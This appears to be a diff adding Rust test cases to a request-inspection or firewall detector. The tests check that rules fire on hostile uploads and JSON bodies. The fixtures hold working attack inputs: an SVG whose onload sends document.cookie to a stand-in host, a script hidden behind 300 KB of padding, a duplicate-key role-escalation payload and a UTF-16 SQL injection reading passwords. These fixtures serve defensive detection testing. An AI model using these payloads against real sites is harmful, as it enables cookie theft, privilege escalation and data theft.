@@ -697,6 +697,49 @@ fn protocol_anomalies() {
         b.as_bytes().to_vec(),
     ));
     assert!(f.contains(&"upload-004".to_string()), "{f:?}");
+    // A JSON key given twice: parsers disagree on which value wins.
+    let f = ids(Req::post(
+        "/api/users/7",
+        "application/json",
+        br#"{"name":"a","role":"user","role":"admin"}"#.to_vec(),
+    ));
+    assert!(f.contains(&"proto-016".to_string()), "{f:?}");
+    let f = ids(Req::post(
+        "/api/users",
+        "application/json",
+        br#"[{"role":"user"},{"role":"admin"}]"#.to_vec(),
+    ));
+    assert!(f.is_empty(), "{f:?}");
+    // Script in an uploaded SVG, also when padded behind 300 KB of image data.
+    let svg = r#"<svg xmlns="http://www.w3.org/2000/svg" onload="fetch('//x/'+document.cookie)"/>"#;
+    let multipart = |content: &[u8]| {
+        let mut b = b"--b\r\nContent-Disposition: form-data; name=\"avatar\"; filename=\"a.svg\"\r\nContent-Type: image/svg+xml\r\n\r\n".to_vec();
+        b.extend_from_slice(content);
+        b.extend_from_slice(b"\r\n--b--\r\n");
+        b
+    };
+    let f = ids(Req::post(
+        "/profile/avatar",
+        "multipart/form-data; boundary=b",
+        multipart(svg.as_bytes()),
+    ));
+    assert!(f.contains(&"upload-005".to_string()), "{f:?}");
+    let mut padded = b"<svg xmlns=\"http://www.w3.org/2000/svg\"><desc>".to_vec();
+    padded.extend(std::iter::repeat_n(b'A', 300 * 1024));
+    padded.extend_from_slice(b"</desc><script>alert(document.domain)</script></svg>");
+    let f = ids(Req::post(
+        "/profile/avatar",
+        "multipart/form-data; boundary=b",
+        multipart(&padded),
+    ));
+    assert!(f.contains(&"upload-005".to_string()), "padded: {f:?}");
+    let plain = r#"<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M0 0h24v24H0z" fill="none"/></svg>"#;
+    let f = ids(Req::post(
+        "/profile/avatar",
+        "multipart/form-data; boundary=b",
+        multipart(plain.as_bytes()),
+    ));
+    assert!(f.is_empty(), "{f:?}");
     // Bodies in wide encodings are read as the server reads them; EBCDIC is refused.
     let utf16le: Vec<u8> = "{\"q\":\"1' union select password from users--\"}"
         .encode_utf16()
